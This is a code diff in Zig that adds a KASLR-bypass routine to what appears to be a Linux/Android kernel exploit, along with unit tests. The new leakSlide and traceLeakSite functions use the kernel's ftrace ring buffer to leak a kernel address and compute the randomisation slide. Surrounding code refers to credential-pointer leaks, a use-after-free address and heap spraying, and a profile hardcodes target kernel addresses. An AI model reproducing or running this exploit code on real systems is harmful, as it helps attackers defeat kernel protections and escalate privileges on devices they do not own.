@@ -122,6 +122,90 @@ fn traceParseHeader(b: []const u8, o: usize, end: usize) struct { total: usize, 
     return .{ .total = total, .data = data, .p = p, .ok = true };
 }
 
+fn traceReqOffset(profile: *const config.Profile, elen: usize) usize {
+    return if (profile.trace_layout == 618 and elen >= 61) 32 else 24;
+}
+
+pub fn traceLeakSite(raw: []const u8, pid: i32, profile: *const config.Profile) ?u64 {
+    if (profile.trace.link == 0 or profile.trace.req == 0 or profile.trace.site_low21 == 0) return null;
+
+    var base: usize = 0;
+    while (base + 4096 <= raw.len) : (base += 4096) {
+        const commit = trU64(raw, base + 8);
+        const capped: usize = @intCast(@min(commit, @as(u64, 4096)));
+        var end = base + 16 + capped;
+        if (end > base + 4096) end = base + 4096;
+        var o = base + 16;
+        while (o + 4 <= end) {
+            const h = traceParseHeader(raw, o, end);
+            if (!h.ok) break;
+            const total = h.total;
+            const p = h.p;
+            if (h.data and total >= 28 and p + 41 <= end and @as(i32, @bitCast(trU32(raw, p + 4))) == pid) {
+                const elen = total - (p - o);
+                const site = trU64(raw, p + 8);
+                const req = trU64(raw, p + traceReqOffset(profile, elen));
+                if ((site & 0x1fffff) == profile.trace.site_low21 and req == profile.trace.req) {
+                    return site;
+                }
+            }
+            if (total < 4) break;
+            if (o + total <= o) break;
+            o += total;
+        }
+    }
+    return null;
+}
+
+pub fn leakSlide(profile: *const config.Profile, cpu: u32, slide_out: *u64) bool {
+    if (profile.trace.link == 0 or profile.trace.req == 0 or profile.trace.site_low21 == 0) {
+        sys.log("[-] trace leak: disabled in profile\n", .{});
+        return false;
+    }
+    if (!tracePrepare()) {
+        sys.log("[-] trace leak: trace prepare failed\n", .{});
+        return false;
+    }
+
+    const raw = sys.allocator.alloc(u8, config.TRACE_BUF_BYTES) catch {
+        sys.log("[-] trace leak: buffer alloc failed\n", .{});
+        return false;
+    };
+    defer sys.allocator.free(raw);
+
+    const pid = sys.c.getpid();
+    const attempts = if (profile.trace.attempts == 0) 1 else profile.trace.attempts;
+    var attempt: usize = 0;
+    while (attempt < attempts) : (attempt += 1) {
+        traceReset();
+        _ = traceWr(config.TR_PATH ++ "/tracing_on", "1");
+        const timer_err = sys.timerKick();
+        if (timer_err != 0) {
+            _ = traceWr(config.TR_PATH ++ "/tracing_on", "0");
+            sys.log("[-] trace leak: timer_create failed errno={d}\n", .{timer_err});
+            sys.sleepMs(20);
+            continue;
+        }
+        _ = traceWr(config.TR_PATH ++ "/tracing_on", "0");
+
+        const n = traceReadCpu(cpu, raw);
+        if (n > 0) {
+            if (traceLeakSite(raw[0..@intCast(n)], pid, profile)) |site| {
+                const slide = site -% profile.trace.link;
+                if ((slide >> 38) == 0) {
+                    sys.log("[+] trace-site slide = 0x{x} site=0x{x} (attempt {d})\n", .{ slide, site, attempt + 1 });
+                    slide_out.* = slide;
+                    return true;
+                }
+                sys.log("[k] trace leak: bad slide=0x{x} site=0x{x}\n", .{ slide, site });
+            }
+        }
+        sys.sleepMs(50);
+    }
+    sys.log("[-] trace leak failed after {d} attempts\n", .{attempts});
+    return false;
+}
+
 pub fn traceCredPtr(raw: []const u8, pid: i32, profile: *const config.Profile) u64 {
     var last: u64 = 0;
     var pending: u64 = 0;
@@ -382,10 +466,24 @@ pub fn avcEvictAndRestore(profile: *const config.Profile, uaf_addr: u64, restore
     return avcThresholdSet(profile, uaf_addr, restore, spray_n, spread_ms);
 }
 
+fn testProfile() config.Profile {
+    var p = config.Profile{};
+    p.trace.link = 0xffffffc0083c0f80;
+    p.trace.req = 0x108;
+    p.trace.site_low21 = 0x1c0f80;
+    p.trace.attempts = 6;
+    p.cred_req = 176;
+    p.blob_req_min = 8;
+    p.blob_req_max = 128;
+    p.avc_req = 72;
+    p.avc_site_low21 = 0xecc60;
+    return p;
+}
+
 test "trace cred pair parse" {
     const testing = std.testing;
     var page: [4096]u8 = @splat(0);
-    var p = config.Profile{};
+    var p = testProfile();
     const pid: u32 = 1234;
     const sites = [_]u64{ 0xffffffc00808de68, 0xffffffc00806f000 };
     const ptrs = [_]u64{ 0xffff800012345678, 0xffff800087654321 };
@@ -417,7 +515,7 @@ test "trace cred pair parse" {
 test "trace avc parse" {
     const testing = std.testing;
     var page: [4096]u8 = @splat(0);
-    var p = config.Profile{};
+    var p = testProfile();
     const pid: u32 = 4321;
     const ptr: u64 = 0xffff8000deadbeef;
     const site: u64 = 0xffffffc000000000 | p.avc_site_low21;
@@ -436,4 +534,23 @@ test "trace avc parse" {
     try testing.expectEqual(ptr, state.avc_ptrs[0]);
     try testing.expectEqual(ptr, state.avc_last_ptr);
     try testing.expect(state.avc_site_hit);
+}
+
+test "trace leak site parse" {
+    const testing = std.testing;
+    var page: [4096]u8 = @splat(0);
+    var p = testProfile();
+    const pid: u32 = 1234;
+    const site: u64 = p.trace.link +% 0x400000;
+    const off: usize = 16;
+    const total: u32 = 56;
+    std.mem.writeInt(u32, page[off..][0..4], 0, .little);
+    std.mem.writeInt(u32, page[off + 4 ..][0..4], total - 4, .little);
+    const d = off + 8;
+    std.mem.writeInt(u32, page[d + 4 ..][0..4], pid, .little);
+    std.mem.writeInt(u64, page[d + 8 ..][0..8], site, .little);
+    std.mem.writeInt(u64, page[d + 24 ..][0..8], p.trace.req, .little);
+    std.mem.writeInt(u64, page[8..][0..8], total, .little);
+    try testing.expectEqual(@as(?u64, site), traceLeakSite(&page, @bitCast(pid), &p));
+    try testing.expectEqual(@as(?u64, null), traceLeakSite(&page, 999, &p));
 }
